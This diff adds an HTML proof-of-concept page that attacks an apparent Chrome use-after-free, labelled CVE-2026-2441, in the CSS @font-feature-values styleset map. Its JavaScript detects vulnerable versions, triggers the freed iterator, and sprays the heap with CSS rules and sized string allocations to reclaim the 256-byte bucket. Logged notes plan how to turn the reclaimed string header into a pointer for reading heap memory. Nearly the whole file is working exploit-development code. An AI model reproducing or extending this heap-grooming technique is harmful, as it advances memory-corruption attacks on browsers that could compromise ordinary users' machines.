@@ -1,0 +1,192 @@
+<!DOCTYPE html>
+<html><head>
+<meta charset="utf-8">
+<title>CVE-2026-2441 - 256-Byte Bucket (4 entries)</title>
+<style>
+body { font-family: monospace; background: #1e1e2e; color: #cdd6f4; padding: 16px; font-size: 11px; }
+.ok { color: #a6e3a1; } .err { color: #f38ba8; } .info { color: #89b4fa; }
+.warn { color: #fab387; } .dim { color: #6c7086; } .leak { color: #f5c2e7; font-weight: bold; }
+.ptr { color: #f9e2af; font-weight: bold; }
+.hdr { background: linear-gradient(135deg, #f38ba8, #dc2626); color: #1e1e2e;
+       padding: 12px 18px; border-radius: 8px; margin-bottom: 16px; }
+.hdr b { font-size: 14px; } .hdr-sub { font-size: 11px; opacity: .8; margin-top: 4px; }
+#log { white-space: pre-wrap; line-height: 1.5; max-height: 85vh; overflow-y: auto; }
+</style>
+
+<!-- Target: 4 entries = 8 buckets × 32 = 256 bytes -->
+<style id="target-small">
+@font-feature-values SmallTarget {
+  @styleset { a1:1; a2:2; a3:3; a4:4; }
+}
+</style>
+</head><body>
+<div class="hdr">
+  <b>CVE-2026-2441 - 256-Byte Bucket + StringImpl Reclaim</b>
+  <div class="hdr-sub">4-entry rule → 256-byte HashMap. StringImpl(244 chars) might reclaim at this size!</div>
+</div>
+<div id="log"></div>
+
+<script>
+"use strict";
+var L = document.getElementById('log');
+function log(m, c) { var s = document.createElement('div'); s.className = c||''; s.textContent = m; L.appendChild(s); }
+function hex32(n) { return '0x' + (n >>> 0).toString(16).padStart(8, '0'); }
+
+var cm = navigator.userAgent.match(/Chrome\/(\d+)/);
+if (cm) log('Chrome ' + cm[1] + (parseInt(cm[1]) < 145 ? ' - VULNERABLE' : ' - PATCHED'), parseInt(cm[1]) < 145 ? 'err' : 'ok');
+
+var sheet = document.getElementById('target-small').sheet;
+var rule = sheet.cssRules[0];
+if (!rule || !rule.styleset) { log('No support', 'err'); }
+else {
+  var map = rule.styleset;
+  log('Map: ' + map.size + ' entries (expect 4)', 'ok');
+  log('4 entries → 8 buckets × 32 bytes = 256-byte bucket', 'info');
+  log('StringImpl(244 chars) = 12-byte header + 244 chars = 256 bytes', 'info');
+  log('', '');
+
+  // ═══ Test 1: CSS spray at 256 bytes (verify UAF works at this size) ═══
+  log('═══ Test 1: CSS spray reclamation at 256 bytes ═══', 'info');
+
+  try {
+    var iter1 = map.entries();
+    iter1.next();
+
+    var ks = []; for (var e of map) ks.push(e[0]);
+    for (var k = 0; k < ks.length; k++) map.delete(ks[k]);
+    for (var r = 0; r < 16; r++) map.set('rh_' + r, [r]);
+
+    // Spray with 4-entry CSS rules (256-byte buckets)
+    var ss = document.createElement('style');
+    document.head.appendChild(ss);
+    for (var i = 0; i < 128; i++) {
+      try {
+        ss.sheet.insertRule(
+          '@font-feature-values CSS256_' + i +
+          ' { @styleset { c1:' + (0xCAFE + i) + '; c2:2; c3:3; c4:4; } }',
+          ss.sheet.cssRules.length
+        );
+      } catch(e) {}
+    }
+
+    var cssHits = 0;
+    for (var rd = 0; rd < 16; rd++) {
+      try {
+        var res = iter1.next();
+        if (res.done) break;
+        var key = String(res.value[0]);
+        if (key.startsWith('c') && key.length <= 3) cssHits++;
+      } catch(ex) {
+        log('  CSS spray CRASH at #' + rd, 'err');
+        break;
+      }
+    }
+    log('CSS spray: ' + cssHits + '/16 reads', cssHits > 8 ? 'ok' : 'warn');
+  } catch(ex) {
+    log('  Test 1 error: ' + ex.message, 'warn');
+  }
+
+  // ═══ Test 2: StringImpl reclamation at 256 bytes ═══
+  log('', '');
+  log('═══ Test 2: StringImpl reclamation at 256-byte bucket ═══', 'info');
+  log('sizeof(StringImpl)=12. Target alloc=256. CharLen=256-12=244.', 'dim');
+  log('Testing lengths 230-260 for exact bucket match.', 'dim');
+  log('', '');
+
+  var STRING_LENGTHS = [];
+  for (var l = 230; l <= 260; l += 2) STRING_LENGTHS.push(l);
+
+  var crashLengths = [];
+  var readLengths = [];
+
+  for (var li = 0; li < STRING_LENGTHS.length; li++) {
+    var strLen = STRING_LENGTHS[li];
+
+    try {
+      // Reset map to 4 entries
+      var ks2 = []; for (var e of map) ks2.push(e[0]);
+      for (var k = 0; k < ks2.length; k++) map.delete(ks2[k]);
+      for (var i = 0; i < 4; i++) map.set('s_' + i, [i + 1]);
+
+      var iter2 = map.entries();
+      iter2.next();
+
+      // Rehash
+      var mks = []; for (var e of map) mks.push(e[0]);
+      for (var k = 0; k < mks.length; k++) map.delete(mks[k]);
+      for (var r = 0; r < 16; r++) map.set('rh2_' + r, [r]);
+
+      // StringImpl spray - UNIQUE strings to avoid dedup
+      var container = document.createElement('div');
+      container.style.display = 'none';
+      document.body.appendChild(container);
+      for (var i = 0; i < 256; i++) {
+        // Each string is unique: different first char
+        var ch = String.fromCharCode(0x41 + (i % 26));
+        var numStr = String(i).padStart(4, '0');
+        var s = numStr;
+        while (s.length < strLen) s += ch;
+        s = s.substring(0, strLen);
+        container.appendChild(document.createTextNode(s));
+      }
+
+      // Try to read
+      var crashed = false;
+      var readKey = '';
+      var readVal = null;
+      try {
+        var res = iter2.next();
+        if (!res.done) {
+          readKey = String(res.value[0]);
+          readVal = res.value[1];
+        }
+      } catch(ex) {
+        crashed = true;
+      }
+
+      container.remove();
+
+      if (crashed) {
+        crashLengths.push(strLen);
+        log('  len=' + strLen + ' (alloc=' + (strLen+12) + ') → CRASH (StringImpl reclaimed!)', 'leak');
+      } else if (readKey !== '' && !readKey.startsWith('s_') && !readKey.startsWith('rh2_')) {
+        readLengths.push({ len: strLen, key: readKey.substring(0, 20) });
+        log('  len=' + strLen + ' → key="' + readKey.substring(0, 20) + '" (non-CSS data!)', 'ptr');
+      }
+      // Don't log "not reclaimed" for clean output
+    } catch(ex) {}
+  }
+
+  log('', '');
+  if (crashLengths.length > 0) {
+    log('StringImpl CRASHES at lengths: [' + crashLengths.join(', ') + ']', 'leak');
+    log('StringImpl reclaims 256-byte bucket! Header bytes cause crash.', 'leak');
+    log('Alloc sizes: [' + crashLengths.map(function(l) { return l + 12; }).join(', ') + ']', 'info');
+    log('', '');
+    log('NEXT: The StringImpl header (refcount=1, length=N, hash) at bytes 0-11', 'info');
+    log('is interpreted as the HashMap key pointer (bytes 0-7).', 'info');
+    log('refcount(4 bytes) + length(4 bytes) = 8-byte "pointer".', 'info');
+    log('On little-endian x64: ptr = 0x00000NNN00000001', 'info');
+    log('where NNN is the string length. If length=244 → ptr=0x000000F400000001', 'info');
+    log('This is a LOW address → likely unmapped → crash.', 'dim');
+    log('', '');
+    log('BUT: If we can make the length LARGE ENOUGH that the pointer', 'info');
+    log('falls in a MAPPED region, the iterator returns heap data!', 'info');
+    log('Need: string length such that 0x00LLLLLL00000001 is mapped.', 'info');
+  } else if (readLengths.length > 0) {
+    log('StringImpl returned non-CSS data at:', 'ptr');
+    for (var i = 0; i < readLengths.length; i++) {
+      log('  len=' + readLengths[i].len + ': key="' + readLengths[i].key + '"', 'ptr');
+    }
+  } else {
+    log('StringImpl did not reclaim at any length (230-260).', 'dim');
+    log('BRP pool isolation may apply at 256-byte bucket too.', 'dim');
+  }
+
+  log('', '');
+  log('═══ SUMMARY ═══', 'info');
+  log('If StringImpl reclaims at 256 bytes but not 512 bytes,', 'info');
+  log('BRP isolation is size-dependent - smaller buckets have weaker isolation.', 'info');
+}
+</script>
+</body></html>
